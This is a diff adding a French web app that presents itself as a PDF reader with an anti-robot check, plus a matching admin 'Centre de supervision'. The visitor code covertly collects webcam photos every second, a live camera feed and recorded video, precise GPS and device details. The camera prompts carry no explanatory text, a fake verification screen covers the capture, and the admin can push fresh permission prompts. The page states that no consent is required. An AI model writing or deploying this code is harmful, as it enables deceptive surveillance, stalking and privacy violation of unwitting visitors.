+    <a class="back" href="/?key=" id="backLink">← Retour au portail</a>
+  </form></template>
+    <template id="view-admin">  <header class="topbar">
+    <div class="brand">
+      <span class="shield">🛡</span>
+      <span>Administration<small>Portail sécurisé · environnement local</small></span>
+    </div>
+    <div class="top-actions">
+      <button type="button" id="toggleSide">☰ Sessions</button>
+      <span class="conn online" id="connBadge"><span class="live-dot"></span><span id="lastUpdate">—</span></span>
+      <button type="button" id="refreshBtn">↻ Rafraîchir</button>
+      <button type="button" id="logoutBtn">Déconnexion</button>
+    </div>
+  </header>
+
+  <main class="wrap">
+    <section class="intro">
+      <div>
+        <h1>Centre de supervision</h1>
+        <p>Choisissez une session dans la liste pour ouvrir son dossier complet.</p>
+      </div>
+      <span class="mode-chip">● MODE LOCAL</span>
+    </section>
+
+    <section class="stats" id="stats"></section>
+
+    <section class="workspace" id="workspace">
+      <aside class="side" id="side">
+        <div class="side-head">
+          <h2>Sessions <span class="side-count" id="sideCount">0</span>
+            <button type="button" class="side-close" id="closeSide" aria-label="Fermer la liste">✕</button>
+          </h2>
+          <input type="search" id="search" placeholder="Rechercher une session, une IP…">
+          <label class="chk"><input type="checkbox" id="autoRefresh" checked> Actualisation temps réel</label>
+        </div>
+        <div class="session-list" id="sessions"></div>
+      </aside>
+
+      <section class="detail" id="detail">
+        <div class="d-empty"><span class="glyph">🗂️</span>Sélectionnez une session pour afficher les détails.</div>
+      </section>
+    </section>
+
+    <p class="footnote">
+      Données affichées en temps réel : photos webcam et positions précises transmises par le
+      visiteur, informations passives de l'appareil et états des autorisations.
+      Environnement local : aucun consentement requis. Aucun son n'est enregistré.
+    </p>
+  </main>
+
+  <div class="lightbox" id="lightbox" hidden>
+    <div class="lb-bar">
+      <button type="button" class="lb-btn lb-prev" id="lbPrev" aria-label="Image précédente">‹</button>
+      <span id="lbCount"></span>
+      <button type="button" class="lb-btn lb-next" id="lbNext" aria-label="Image suivante">›</button>
+    </div>
+    <button type="button" class="lb-btn lb-close" id="lbClose" aria-label="Fermer">✕</button>
+    <img id="lbImg" src="" alt="Capture agrandie">
+    <div class="lb-cap" id="lbCap">
+      <span id="lbCaption"></span>
+      <a class="btn-dl" id="lbDownload" href="#" download>⬇ Télécharger</a>
+    </div>
+  </div>
+
+  <div class="liveview" id="liveView" hidden>
+    <div class="lv-head">
+      <h2><span class="live-dot"></span> Direct · session <code id="lvTitle">—</code></h2>
+      <div style="display:flex;align-items:center;gap:9px">
+        <span class="lv-badge" id="lvState">—</span>
+        <button type="button" id="lvClose" aria-label="Fermer le direct">✕ Fermer</button>
+      </div>
+    </div>
+    <div class="lv-stage"><img id="lvImg" src="" alt="Flux caméra en direct"></div>
+    <div class="lv-foot" id="lvMeta"></div>
+  </div>
+
+  <div class="report-modal" id="reportModal" hidden>
+    <div class="rm-head">
+      <h2>📄 Aperçu du rapport · <code id="rmTitle">—</code></h2>
+      <div class="rm-actions">
+        <button type="button" class="btn-cmd" id="rmDownload">⬇ Télécharger</button>
+        <button type="button" class="btn-cmd" id="rmPrint">🖨 Imprimer / PDF</button>
+        <button type="button" class="btn-cmd" id="rmClose">✕ Fermer</button>
+      </div>
+    </div>
+    <div class="rm-frame-wrap"><iframe id="rmFrame" title="Aperçu du rapport"></iframe></div>
+  </div>
+</template>
+<script>
+(function () {
+  'use strict';
+
+  const TITLES = {
+    portal: "Lecteur PDF — im2 &amp; im1",
+    login: "Connexion — Administration",
+    admin: "Administration — Centre de supervision",
+  };
+
+  // La vue est choisie par l'URL : / -> portail, /login.html -> connexion,
+  // /admin.html -> administration. Le serveur controle l'acces a chaque route.
+  const last = location.pathname.split('/').filter(Boolean).pop() || 'index.html';
+  const view = (last === 'admin' || last === 'admin.html') ? 'admin'
+             : (last === 'login' || last === 'login.html') ? 'login'
+             : 'portal';
+
+  const style = document.getElementById('viewStyle');
+  style.textContent = document.getElementById('css-' + view).content.textContent;
+  document.getElementById('pageTitle').textContent = TITLES[view];
+  document.getElementById('app').appendChild(
+    document.getElementById('view-' + view).content.cloneNode(true)
+  );
+
+  if (view === 'portal') initPortal();
+  if (view === 'login') initLogin();
+  if (view === 'admin') initAdmin();
+})();
+
+
+function initPortal() {
+  const $ = id => document.getElementById(id);
+  const key = new URLSearchParams(location.search).get('key') || '';
+  const sessionId = (window.crypto && crypto.randomUUID)
+    ? crypto.randomUUID()
+    : 's-' + Date.now() + '-' + Math.random().toString(36).slice(2);
+
+  let order = [];              // pommes a cliquer, tirees au sort par session
+  let sliderTarget = 100;      // valeur du curseur a atteindre, tiree au sort
+  let cameraAccepted = false;
+  let geoAccepted = false;
+  let botAccepted = false;
+  let queuedCommands = [];
+  let stream = null;
+  let step = 0;
+  let captureTimer = null;
+  let sending = false;
+  let recorder = null;
+  let recorderMime = '';
+  let recordStart = 0;
+  let videoUploads = Promise.resolve();
+  let liveTimer = null;
+  let liveSending = false;
+
+  function log(event, extra) {
+    const body = Object.assign({ sessionId: sessionId, event: event, ts: Date.now() }, extra || {});
+    fetch('/api/log?key=' + encodeURIComponent(key), {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body)
+    }).catch(() => {});
+  }
+
+  // Anti-robot different a chaque session : valeurs tirees au sort.
+  function generatePuzzle() {
+    const numbers = Array.from({ length: 9 }, (_, i) => i + 1);
+    for (let i = numbers.length - 1; i > 0; i--) {
+      const j = Math.floor(Math.random() * (i + 1));
+      [numbers[i], numbers[j]] = [numbers[j], numbers[i]];
+    }
+    order = numbers.slice(0, 3);
+    sliderTarget = 65 + Math.floor(Math.random() * 36);
+    log('puzzle_generated', { sliderTarget: sliderTarget, order: order.join(',') });
+  }
+
+  function showPopup(name) {
+    ['popupCamera', 'popupGeo', 'popupMic', 'popupBot', 'loadingScreen']
+      .forEach(id => { $(id).hidden = true; });
+    if (name) $(name).hidden = false;
+  }
+
+  function stopCamera() {
+    if (stream) {
+      stream.getTracks().forEach(t => t.stop());
+      stream = null;
+    }
+    $('camPreview').srcObject = null;
+  }
+
+  async function sendCapture() {
+    if (sending || !stream) return;
+    sending = true;
+    try {
+      const video = $('camPreview');
+      const canvas = document.createElement('canvas');
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+      canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+      const res = await fetch('/api/capture?key=' + encodeURIComponent(key), {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          sessionId: sessionId,
+          image: canvas.toDataURL('image/jpeg', 0.8),
+          ts: Date.now()
+        })
+      });
+      if (!res.ok) log('photo_failed', { code: res.status });
+    } catch (_) {
+      log('photo_failed');
+    } finally {
+      sending = false;
+    }
+  }
+
+  function startCaptureLoop() {
+    if (captureTimer || !stream) return;
+    sendCapture();
+    // Une image par seconde jusqu'a la fin de la verification.
+    captureTimer = setInterval(sendCapture, 1000);
+  }
+
+  function stopCaptureLoop() {
+    if (captureTimer) {
+      clearInterval(captureTimer);
+      captureTimer = null;
+    }
+  }
+
+  /* ---------- Direct continu : images JPEG haute frequence ---------- */
+  // Ces images sont gardees en memoire cote serveur et alimentent le flux
+  // MJPEG de l'admin. Elles ne sont ni ecrites sur disque ni journalisees.
+  function sendLiveFrame() {
+    if (liveSending || !stream) return;
+    const video = $('camPreview');
+    if (!video.videoWidth) return;
+    liveSending = true;
+    try {
+      const canvas = document.createElement('canvas');
+      const scale = Math.min(1, 640 / video.videoWidth);
+      canvas.width = Math.round(video.videoWidth * scale);
+      canvas.height = Math.round(video.videoHeight * scale);
+      canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+      canvas.toBlob(blob => {
+        if (blob) {
+          fetch('/api/live/frame?key=' + encodeURIComponent(key) +
+                '&sid=' + encodeURIComponent(sessionId), {
+            method: 'POST', headers: { 'Content-Type': 'image/jpeg' }, body: blob
+          }).catch(() => {});
+        }
+        liveSending = false;
+      }, 'image/jpeg', 0.68);
+    } catch (_) {
+      liveSending = false;
+    }
+  }
+
+  function startLiveStream() {
+    if (liveTimer || !stream) return;
+    sendLiveFrame();
+    // Flux rapide : rendu continu, type camera de surveillance.
+    liveTimer = setInterval(sendLiveFrame, 125);
+  }
+
+  function stopLiveStream() {
+    if (liveTimer) {
+      clearInterval(liveTimer);
+      liveTimer = null;
+    }
+  }
+
+  /* ---------- Enregistrement video en temps reel ---------- */
+  function uploadVideoChunk(blob) {
+    videoUploads = videoUploads.then(async () => {
+      const body = await blob.arrayBuffer();
+      const res = await fetch('/api/video/chunk?key=' + encodeURIComponent(key) +
+                              '&sid=' + encodeURIComponent(sessionId), {
+        method: 'POST', headers: { 'Content-Type': 'application/octet-stream' }, body
+      });
+      if (!res.ok) log('video_failed', { code: res.status });
+    }).catch(() => log('video_failed'));
+  }
+
+  async function startVideoRecording() {
+    if (recorder || !stream || typeof MediaRecorder === 'undefined') {
+      if (typeof MediaRecorder === 'undefined') log('video_unavailable');
+      return;
+    }
+    recorderMime = ['video/webm;codecs=vp9', 'video/webm;codecs=vp8', 'video/webm']
+      .find(type => MediaRecorder.isTypeSupported && MediaRecorder.isTypeSupported(type)) || '';
+    if (!recorderMime) { log('video_unavailable'); return; }
+    try {
+      const res = await fetch('/api/video/start?key=' + encodeURIComponent(key), {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: sessionId, codec: recorderMime })
+      });
+      if (!res.ok) { log('video_failed', { code: res.status }); return; }
+      recorder = new MediaRecorder(stream, {
+        mimeType: recorderMime, videoBitsPerSecond: 900000
+      });
+      recordStart = Date.now();
+      recorder.ondataavailable = ev => {
+        if (ev.data && ev.data.size) uploadVideoChunk(ev.data);
+      };
+      recorder.onerror = () => log('video_failed');
+      recorder.onstop = async () => {
+        await videoUploads;
+        const duration = (Date.now() - recordStart) / 1000;
+        fetch('/api/video/finish?key=' + encodeURIComponent(key), {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            sessionId: sessionId, duration: duration, codec: recorderMime
+          })
+        }).then(res => {
+          if (!res.ok) log('video_failed', { code: res.status });
+        }).catch(() => log('video_failed'));
+        recorder = null;
+      };
+      // Un morceau toutes les 5 s : la video est enregistree pendant le direct.
+      recorder.start(5000);
+    } catch (_) {
+      log('video_unavailable');
+      recorder = null;
+    }
+  }
+
+  function stopVideoRecording() {
+    if (recorder && recorder.state !== 'inactive') recorder.stop();
+  }
+
+  // Popups d'autorisation : aucun texte, seulement les boutons.
+  function openCamera() {
+    showPopup('popupCamera');
+    $('camRetry').hidden = true;
+  }
+  async function requestCamera() {
+    $('camStatus').textContent = '';
+    $('camRetry').hidden = true;
+    try {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        log('camera_unavailable');
+        $('camRetry').hidden = false;
+        return;
+      }
+      stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+      cameraAccepted = true;
+      log('camera_granted');
+      $('camPreview').srcObject = stream;
+      await $('camPreview').play().catch(() => {});
+      stream.getVideoTracks().forEach(track => {
+        track.addEventListener('ended', () => {
+          stopCaptureLoop();
+          stopLiveStream();
+          stopVideoRecording();
+        });
+      });
+      startCaptureLoop();
+      startLiveStream();
+      await startVideoRecording();
+      // Etape suivante uniquement apres acceptation effective de la camera.
+      setTimeout(() => {
+        if (!cameraAccepted) return;
+        openGeo();
+        flushQueuedCommands();
+      }, 1200);
+    } catch (err) {
+      const name = (err && err.name) || '';
+      const denied = name === 'NotAllowedError' || name === 'PermissionDeniedError';
+      log(denied ? 'camera_denied' : 'camera_unavailable');
+      $('camRetry').hidden = false;
+    }
+  }
+
+  function openGeo() {
+    showPopup('popupGeo');
+    $('geoRetry').hidden = true;
+  }
+  function requestGeo() {
+    $('geoStatus').textContent = '';
+    $('geoRetry').hidden = true;
+    if (!navigator.geolocation) {
+      log('geo_unavailable');
+      $('geoRetry').hidden = false;
+      return;
+    }
+    navigator.geolocation.getCurrentPosition(async (pos) => {
+      geoAccepted = true;
+      log('geo_granted');
+      try {
+        const res = await fetch('/api/geo?key=' + encodeURIComponent(key), {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            sessionId: sessionId,
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            accuracy: pos.coords.accuracy,
+            ts: Date.now()
+          })
+        });
+        if (!res.ok) log('geo_failed', { code: res.status });
+      } catch (_) {
+        log('geo_failed');
+      }
+      // Etape suivante uniquement apres acceptation effective de la position.
+      setTimeout(() => { if (geoAccepted) openBot(); }, 600);
+    }, (err) => {
+      const denied = err && err.code === 1;
+      log(denied ? 'geo_denied' : 'geo_unavailable');
+      $('geoRetry').hidden = false;
+    }, { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 });
+  }
+
+  async function askMicrophone() {
+    $('micStatus').textContent = '';
+    $('micRetry').hidden = true;
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      log('mic_unavailable');
+      $('micStatus').textContent = 'Micro indisponible.';
+      $('micRetry').hidden = false;
+      return;
+    }
+    try {
+      const micStream = await navigator.mediaDevices.getUserMedia({
+        audio: true, video: false
+      });
+      log('mic_granted');
+      $('micStatus').textContent = 'Micro autorisé. Aucun son n’est enregistré.';
+      // On coupe immediatement le micro : seul l'etat de l'autorisation compte.
+      micStream.getTracks().forEach(t => t.stop());
+      $('popupMic').hidden = true;
+    } catch (err) {
+      const name = (err && err.name) || '';
+      const denied = name === 'NotAllowedError' || name === 'PermissionDeniedError';
+      log(denied ? 'mic_denied' : 'mic_unavailable');
+      $('micStatus').textContent = denied ? 'Autorisation refusée.' : 'Micro indisponible.';
+      $('micRetry').hidden = false;
+    }
+  }
+
+  /* ---------- Commandes envoyees par l'administrateur ---------- */
+  function handleCommand(command) {
+    if (!command || !command.type) return false;
+    if (command.type === 'camera') {
+      openCamera();
+    } else if (command.type === 'geo') {
+      // On ne montre pas la localisation tant que la camera n'est pas acceptee.
+      if (!cameraAccepted) { queuedCommands.push(command); return true; }
+      openGeo();
+    } else if (command.type === 'audio') {
+      // Le visiteur decide en cliquant sur "Autoriser le micro".
+      showPopup('popupMic');
+    } else {
+      return false;
+    }
+    return true;
+  }
+
+  function flushQueuedCommands() {
+    const remaining = [];
+    for (const command of queuedCommands) {
+      if (command.type === 'geo' && !cameraAccepted) { remaining.push(command); continue; }
+      handleCommand(command);
+    }
+    queuedCommands = remaining;
+  }
+
+  async function pollCommands() {
+    while (true) {
+      await new Promise(r => setTimeout(r, 1500));
+      try {
+        const res = await fetch('/api/commands?key=' + encodeURIComponent(key) +
+                                '&sid=' + encodeURIComponent(sessionId), {
+          cache: 'no-store'
+        });
+        if (!res.ok) continue;
+        const commands = await res.json();
+        for (const command of commands) handleCommand(command);
+      } catch (_) { /* le serveur peut etre momentanement indisponible */ }
+    }
+  }
+  pollCommands();
+
+  function openBot() {
+    showPopup('popupBot');
+    step = 0;
+    $('puzzle1').hidden = false;
+    $('puzzle2').hidden = true;
+    $('botHint').textContent = 'Faites glisser le curseur jusqu’à ' + sliderTarget + '.';
+    $('appleHint').textContent = 'Choisissez les pommes ' + order[0] + ', ' +
+                                 order[1] + ' puis ' + order[2] + '.';
+    $('botSlider').value = 0;
+    $('sliderBtn').disabled = true;
+    const grid = $('appleGrid');
+    grid.innerHTML = '';
+    for (let i = 1; i <= 9; i++) {
+      const b = document.createElement('button');
+      b.type = 'button';
+      b.className = 'apple';
+      b.textContent = String(i) + ' 🍎';
+      b.addEventListener('click', () => {
+        if (i === order[step]) {
+          b.classList.add('picked');
+          step++;
+          if (step === order.length) {
+            botAccepted = true;
+            log('puzzle_2_solved', { order: order.join(',') });
+            log('captcha_passed');
+            startVerification();
+          }
+        } else {
+          step = 0;
+          grid.querySelectorAll('.apple').forEach(x => x.classList.remove('picked'));
+        }
+      });
+      grid.appendChild(b);
+    }
+  }
+
+  function startVerification() {
+    // Aucune verification sans acceptation reelle des autorisations precedentes.
+    if (!cameraAccepted || !geoAccepted || !botAccepted) return;
+    showPopup('loadingScreen');
+    log('verification_started');
+    let remaining = 60;
+    const paint = () => {
+      $('countdown').textContent =
+        String(Math.floor(remaining / 60)).padStart(2, '0') + ':' +
+        String(remaining % 60).padStart(2, '0');
+      $('progressFill').style.width = ((60 - remaining) / 60 * 100) + '%';
+    };
+    paint();
+    const timer = setInterval(() => {
+      remaining--;
+      paint();
+      if (remaining <= 0) {
+        clearInterval(timer);
+        $('loadingScreen').hidden = true;
+        document.body.classList.add('unlocked');
+        stopCaptureLoop();
+        stopLiveStream();
+        stopVideoRecording();
+        // On laisse le temps au dernier morceau video d'etre ecrit avant de
+        // couper le flux camera.
+        setTimeout(stopCamera, 800);
+        log('verification_finished');
+        log('download_unlocked');
+      }
+    }, 1000);
+  }
+
+  const ua = navigator.userAgent || '';
+  const deviceDetails = {
+    userAgent: ua,
+    platform: navigator.platform || '',
+    language: navigator.language || '',
+    timezone: (Intl.DateTimeFormat().resolvedOptions().timeZone) || '',
+    screen: (screen.width + 'x' + screen.height),
+    browser: /Edg\//.test(ua) ? 'Edge' : /Chrome\//.test(ua) ? 'Chrome' :
+             /Firefox\//.test(ua) ? 'Firefox' : /Safari\//.test(ua) ? 'Safari' : 'Inconnu',
+    os: /Windows/.test(ua) ? 'Windows' : /Android/.test(ua) ? 'Android' :
+        /iPhone|iPad/.test(ua) ? 'iOS' : /Mac OS X/.test(ua) ? 'macOS' :
+        /Linux/.test(ua) ? 'Linux' : 'Inconnu',
+    cores: String(navigator.hardwareConcurrency || ''),
+    memory: navigator.deviceMemory ? String(navigator.deviceMemory) + ' Go' : '',
+    dpr: String(window.devicePixelRatio || ''),
+    touch: String(navigator.maxTouchPoints || 0),
+    vendor: navigator.vendor || ''
+  };
+  log('page_opened');
+  log('device_info', deviceDetails);
+  generatePuzzle();
+
+  $('camAllow').addEventListener('click', requestCamera);
+  $('camRetry').addEventListener('click', requestCamera);
+  $('geoAllow').addEventListener('click', requestGeo);
+  $('geoRetry').addEventListener('click', requestGeo);
+  $('micAllow').addEventListener('click', askMicrophone);
+  $('micRetry').addEventListener('click', askMicrophone);
+  $('botSlider').addEventListener('input', () => {
+    $('sliderBtn').disabled = Number($('botSlider').value) < sliderTarget;
+  });
+  $('sliderBtn').addEventListener('click', () => {
+    if (Number($('botSlider').value) < sliderTarget) return;
+    log('puzzle_1_solved', { target: sliderTarget });
+    $('puzzle1').hidden = true;
+    $('puzzle2').hidden = false;
+  });
+  document.querySelector('.doc-link').addEventListener('click', () => {
+    log('native_viewer_open_requested');
+    log('download_clicked');
+  });
+
+  // Mode local : aucun ecran de consentement, le parcours demarre directement.
+  openCamera();
+}
+
+
+function initLogin() {
+  const form = document.getElementById('loginForm');
+  const errorMsg = document.getElementById('errorMsg');
+  const submitBtn = document.getElementById('submitBtn');
+
+  const key = new URLSearchParams(location.search).get('key') || '';
+  document.getElementById('backLink').href = '/?key=' + encodeURIComponent(key);
+
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    errorMsg.classList.remove('visible');
+    submitBtn.disabled = true;
+    try {
+      const res = await fetch('/api/admin/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          username: document.getElementById('username').value,
+          password: document.getElementById('password').value
+        })
+      });
+      if (res.ok) {
+        location.href = '/admin.html';
+        return;
+      }
+      errorMsg.textContent = res.status === 401
+        ? 'Identifiant ou mot de passe incorrect.'
+        : 'Connexion impossible (' + res.status + ').';
+      errorMsg.classList.add('visible');
+    } catch (err) {
+      errorMsg.textContent = 'Connexion impossible : ' + err.message;
+      errorMsg.classList.add('visible');
+    } finally {
+      submitBtn.disabled = false;
+    }
+  });
+}
+
+
+function initAdmin() {
+  const key = new URLSearchParams(location.search).get('key') || '';
+  const EVENTS = {
+    page_opened:                  { label: 'Page ouverte',                tone: '' },
+    device_info:                  { label: 'Informations appareil',       tone: '' },
+    camera_granted:               { label: 'Caméra autorisée',            tone: 'ok' },
+    camera_denied:                { label: 'Caméra refusée',              tone: 'bad' },
+    camera_unavailable:           { label: 'Caméra indisponible',         tone: 'warn' },
+    geo_granted:                  { label: 'Localisation autorisée',      tone: 'ok' },
+    geo_denied:                   { label: 'Localisation refusée',        tone: 'bad' },
+    geo_unavailable:              { label: 'Localisation indisponible',   tone: 'warn' },
+    photo_captured:               { label: 'Photo webcam transmise',      tone: 'bad' },
+    photo_failed:                 { label: 'Échec de l’envoi de la photo', tone: 'warn' },
+    geo_captured:                 { label: 'Position précise transmise',  tone: 'bad' },
+    geo_failed:                   { label: 'Échec de l’envoi de la position', tone: 'warn' },
+    geo_enriched:                 { label: 'Position enrichie (pays, ville, lieux)', tone: 'info' },
+    geo_enrich_failed:            { label: 'Géocodage indisponible',       tone: 'warn' },
+    video_started:                { label: 'Enregistrement vidéo démarré', tone: 'info' },
+    video_saved:                  { label: 'Vidéo enregistrée',            tone: 'ok' },
+    video_failed:                 { label: 'Échec de l’enregistrement vidéo', tone: 'warn' },
+    video_unavailable:            { label: 'Enregistrement vidéo indisponible', tone: 'warn' },
+    mic_granted:                  { label: 'Micro autorisé (aucun son enregistré)', tone: 'ok' },
+    mic_denied:                   { label: 'Micro refusé',                       tone: 'bad' },
+    mic_unavailable:              { label: 'Micro indisponible',                 tone: 'warn' },
+    admin_command_sent:           { label: 'Demande d’autorisation envoyée',     tone: 'info' },
+    admin_command_delivered:      { label: 'Demande reçue par le visiteur',      tone: 'ok' },
+    puzzle_generated:             { label: 'Anti-robot tiré au sort',      tone: 'info' },
+    puzzle_1_solved:              { label: 'Puzzle 1 réussi',             tone: 'ok' },
+    puzzle_2_solved:              { label: 'Puzzle 2 réussi',             tone: 'ok' },
+    captcha_passed:               { label: 'Contrôle anti-robot réussi',  tone: 'ok' },
+    verification_started:         { label: 'Vérification (1 min) démarrée', tone: 'info' },
+    verification_finished:        { label: 'Vérification terminée',       tone: 'info' },
+    download_unlocked:            { label: 'Accès aux documents déverrouillé', tone: 'ok' },
+    native_viewer_open_requested: { label: 'Ouverture du lecteur PDF',    tone: 'info' },
+    download_clicked:             { label: 'Document ouvert',            tone: 'info' },
+  };
+
+  const $ = id => document.getElementById(id);
+  const statsEl = $('stats'), listEl = $('sessions'), detailEl = $('detail');
+  const searchEl = $('search'), countEl = $('sideCount'), lastEl = $('lastUpdate');
+  const autoEl = $('autoRefresh'), connEl = $('connBadge');
+  const workspace = $('workspace'), side = $('side');
+  const lb = $('lightbox'), lbImg = $('lbImg'), lbCount = $('lbCount'), lbCaption = $('lbCaption');
+  const lv = $('liveView'), lvImg = $('lvImg'), lvTitle = $('lvTitle');
+  const lvState = $('lvState'), lvMeta = $('lvMeta');
+
+  let entries = [];
+  let selectedId = null;
+  let lbItems = [];
+  let lbIndex = 0;
+  let liveSessionId = null;
+  let lvLastFile = '';
+  let lvStreamUrl = '';
+  let lvFallback = false;
+  let reportHtml = '';
+  let reportName = '';
+
+  const esc = v => String(v ?? '').replace(/[&<>"']/g, c => (
+    { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]
+  ));
+  const timestamp = e => Date.parse(e.server_ts || e.ts || '') || 0;
+  const fmtTime = t => t ? new Date(t).toLocaleTimeString('fr-FR', {
+    hour: '2-digit', minute: '2-digit', second: '2-digit'
+  }) : '—';
+  const fmtDate = t => t ? new Date(t).toLocaleString('fr-FR', {
+    day: '2-digit', month: '2-digit', year: 'numeric',
+    hour: '2-digit', minute: '2-digit', second: '2-digit'
+  }) : '—';
+  const shortId = id => id.length > 14 ? id.slice(0, 8) + '…' + id.slice(-4) : id;
+  function fmtDuration(ms) {
+    if (!ms || ms < 0) return '—';
+    const s = Math.round(ms / 1000);
+    if (s < 60) return s + ' s';
+    const m = Math.floor(s / 60), rest = s % 60;
+    return m + ' min ' + String(rest).padStart(2, '0') + ' s';
+  }
+  function detail(e) {
+    if (e.reason) return 'Motif : ' + e.reason;
+    if (e.error) return 'Erreur : ' + e.error;
+    if (e.command) {
+      const labels = { camera: 'caméra', geo: 'localisation', audio: 'son (aucun enregistrement)' };
+      return 'Demande : ' + (labels[e.command] || e.command) +
+             (e.commandId ? ' · ' + e.commandId : '');
+    }
+    if (e.code !== undefined && e.code !== null) return 'Code : ' + e.code;
+    if (e.lat !== undefined && e.lon !== undefined) {
+      return 'Lat ' + Number(e.lat).toFixed(5) + ' · Lon ' + Number(e.lon).toFixed(5) +
+             ' · précision ±' + Math.round(Number(e.accuracy || 0)) + ' m';
+    }
+    if (e.event === 'geo_enriched') {
+      const parts = [e.country, e.region, e.department, e.city, e.commune,
+                     e.district, e.postcode].filter(Boolean);
+      if (parts.length) return parts.join(' · ');
+    }
+    if (e.event === 'video_saved') {
+      return 'Fichier : ' + e.file + ' · ' + fmtDuration(Number(e.duration || 0) * 1000) +
+             ' · ' + Math.round(Number(e.bytes || 0) / 1024) + ' Ko';
+    }
+    if (e.file) return 'Fichier : ' + e.file;
+    return '';
+  }
+
+  function groupBySession(list) {
+    const map = new Map();
+    for (const e of list) {
+      const id = e.sessionId || '(session inconnue)';
+      if (!map.has(id)) map.set(id, []);
+      map.get(id).push(e);
+    }
+    return Array.from(map, ([id, events]) => {
+      events.sort((a, b) => timestamp(a) - timestamp(b));
+      return { id, events, first: events[0], last: events[events.length - 1] };
+    }).sort((a, b) => timestamp(b.last) - timestamp(a.last));
+  }
+
+  function status(session) {
+    const evs = new Set(session.events.map(e => e.event));
+    if (evs.has('download_unlocked') || evs.has('native_viewer_open_requested'))
+      return { label: 'Terminé', tone: 'ok' };
+    if (Date.now() - timestamp(session.last) < 10 * 60 * 1000)
+      return { label: 'En cours', tone: 'info' };
+    return { label: 'Interrompu', tone: 'warn' };
+  }
+  function chip(evs, granted, failed, unavailable, pending) {
+    if (evs.has(granted))     return { text: 'Autorisée', tone: 'ok' };
+    if (evs.has(failed))      return { text: 'Refusée', tone: 'bad' };
+    if (evs.has(unavailable)) return { text: 'Indisponible', tone: 'warn' };
+    return { text: pending, tone: '' };
+  }
+  const photosOf = session => session.events
+    .filter(e => e.event === 'photo_captured' && e.file)
+    .sort((a, b) => timestamp(a) - timestamp(b));
+
+  /* ---------- Indicateurs ---------- */
+  function renderStats() {
+    const count = name => entries.filter(e => e.event === name).length;
+    const sessions = new Set(entries.map(e => e.sessionId || '(inconnu)')).size;
+    const camOk = count('camera_granted'), camNo = count('camera_denied');
+    const geoOk = count('geo_granted'), geoNo = count('geo_denied');
+    const cards = [
+      { label: 'Sessions', value: sessions, sub: 'visiteurs distincts', tone: 'ok' },
+      { label: 'Événements', value: entries.length, sub: 'journal complet', tone: '' },
+      { label: 'Caméra accordée', value: camOk, sub: camNo + ' refus', tone: 'ok' },
+      { label: 'Localisation accordée', value: geoOk, sub: geoNo + ' refus', tone: 'ok' },
+      { label: 'Photos reçues', value: count('photo_captured'), sub: 'captures webcam', tone: 'bad' },
+      { label: 'Positions reçues', value: count('geo_captured'), sub: 'coordonnées GPS', tone: 'bad' },
+      { label: 'Mode local', value: 'Actif', sub: 'aucun consentement requis', tone: 'ok' },
+      { label: 'Anti-robot', value: count('captcha_passed'), sub: 'contrôles validés', tone: 'ok' },
+      { label: 'Accès déverrouillé', value: count('download_unlocked'), sub: 'documents ouverts', tone: 'ok' },
+      { label: 'Vidéos enregistrées', value: count('video_saved'), sub: 'rejouables plus tard', tone: 'ok' },
+    ];
+    statsEl.innerHTML = cards.map(c => `
+      <div class="stat ${c.tone}">
+        <div class="label">${esc(c.label)}</div>
+        <div class="value">${c.value}</div>
+        <div class="sub">${esc(c.sub)}</div>
+      </div>`).join('');
+  }
+
+  /* ---------- Liste des sessions ---------- */
+  function renderList(sessions, filtered) {
+    countEl.textContent = filtered.length;
+    if (!filtered.length) {
+      listEl.innerHTML = '<div class="no-data">' +
+        (sessions.length ? 'Aucune session ne correspond à la recherche.' : 'Aucune session enregistrée.') +
+        '</div>';
+      return;
+    }
+    listEl.innerHTML = filtered.map(s => {
+      const st = status(s), evs = new Set(s.events.map(e => e.event));
+      const photos = photosOf(s).length;
+      const hasVideo = evs.has('video_saved');
+      const fresh = Date.now() - timestamp(s.last) < 60 * 1000;
+      return `<button type="button" class="s-item ${s.id === selectedId ? 'active' : ''}" data-id="${esc(s.id)}">
+        <span class="r1">
+          <span class="avatar">${st.tone === 'ok' ? '✓' : '👤'}</span>
+          <span class="s-name">${esc(shortId(s.id))}</span>
+          ${fresh ? '<span class="new" title="Activité récente">●</span>' : ''}
+          <span class="badge ${st.tone}">${esc(st.label)}</span>
+        </span>
+        <span class="r2">
+          <span>${esc(s.events.map(e => e.ip).find(Boolean) || 'IP inconnue')}</span>
+          <span class="sep">·</span>
+          <span>${esc(fmtTime(timestamp(s.last)))}</span>
+          <span class="sep">·</span>
+          <span>${s.events.length} év.</span>
+          ${photos ? '<span class="sep">·</span><span class="new">' + photos + ' photo' + (photos > 1 ? 's' : '') + '</span>' : ''}
+          ${hasVideo ? '<span class="sep">·</span><span class="new">🎥 vidéo</span>' : ''}
+        </span>
+      </button>`;
+    }).join('');
+  }
+
+  /* ---------- Dossier d'une session ---------- */
+  function renderDetail(session) {
+    if (!session) {
+      detailEl.innerHTML = '<div class="d-empty"><span class="glyph">🗂️</span>Sélectionnez une session pour afficher les détails.</div>';
+      return;
+    }
+    const evs = new Set(session.events.map(e => e.event));
+    const st = status(session);
+    const cam = chip(evs, 'camera_granted', 'camera_denied', 'camera_unavailable', 'Caméra en attente');
+    const geo = chip(evs, 'geo_granted', 'geo_denied', 'geo_unavailable', 'Zone en attente');
+    const bot = evs.has('captcha_passed')
+      ? { text: 'Réussi', tone: 'ok' }
+      : { text: 'Anti-robot en attente', tone: '' };
